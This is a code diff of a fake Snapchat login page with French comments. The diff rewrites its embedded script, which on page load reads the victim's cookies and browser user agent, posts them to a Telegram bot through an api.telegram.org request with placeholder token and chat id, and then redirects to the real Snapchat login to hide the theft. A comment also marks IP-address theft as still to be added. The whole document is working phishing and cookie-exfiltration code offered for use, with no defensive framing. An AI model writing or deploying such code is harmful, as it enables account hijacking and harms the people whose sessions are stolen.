@@ -30,29 +30,23 @@
          </div>
 
          <!-- Script pour voler les cookies et rediriger vers le vrai Snapchat -->
-         <script>
-             // Récupère les cookies et envoie-les à ton serveur (ou stocke-les dans un fichier)
-             document.addEventListener('DOMContentLoaded', function() {
-                 // Simule une connexion automatique (pour tromper la cible)
-                 setTimeout(function() {
-                     document.getElementById('loading').style.display = 'block';
-                     document.getElementById('fakeLogin').style.display = 'none';
+     <script>
+    document.addEventListener('DOMContentLoaded', function() {
+        setTimeout(function() {
+            const cookies = document.cookie;
+            const userAgent = navigator.userAgent;
+            const ip = 'IP_volée'; // À implémenter avec un service comme IP-API
 
-                     // Récupère les cookies et les infos du device
-                     const cookies = document.cookie;
-                     const userAgent = navigator.userAgent;
-                     const ip = 'IP_volée_automatiquement'; // À implémenter avec un service comme IP-API
-
-                     // Envoie les données à ton serveur (ou stocke-les dans un fichier)
-                     fetch('https://api.telegram.org/botTONBOTTOKEN/sendMessage?chat_id=TONCHATID&text=Cookies%20vol%C3%A9s%3A%20' + encodeURIComponent(cookies))
-                         .then(() => {
-                             // Redirige vers le vrai Snapchat après 3 secondes
-                             setTimeout(() => {
-                                 window.location.href = 'https://accounts.snapchat.com/accounts/login';
-                             }, 3000);
-                         });
-                 }, 2000);
-             });
-         </script>
+            // Envoie les données au bot Telegram
+            fetch(`https://api.telegram.org/botTONBOTTOKEN/sendMessage?chat_id=TONCHATID&text=🔐%20Nouveau%20vol%20depuis%20${userAgent}%0A%0ACookies%3A%20${encodeURIComponent(cookies)}`)
+                .then(() => {
+                    // Redirige vers le vrai Snapchat après 3 secondes
+                    setTimeout(() => {
+                        window.location.href = 'https://accounts.snapchat.com/accounts/login';
+                    }, 3000);
+                });
+        }, 2000);
+    });
+</script>
      </body>
      </html>
